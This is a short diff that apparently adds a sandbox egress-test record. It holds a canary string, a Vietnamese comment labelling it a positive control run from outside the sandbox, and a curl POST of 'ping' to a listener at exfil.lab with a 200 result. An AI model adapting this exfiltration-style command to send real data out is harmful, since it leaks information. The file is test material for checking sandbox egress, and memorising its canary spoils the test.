@@ -1,0 +1,4 @@
+canary: LOGIX_CANARY_c39bcb40bff0bcdf
+# Đối chứng dương: ping tới listener từ NGOÀI sandbox
+$ curl -sS -o /dev/null -w "%{http_code}" -X POST http://exfil.lab:8099/collect -d ping
+http=200 (exit 0)
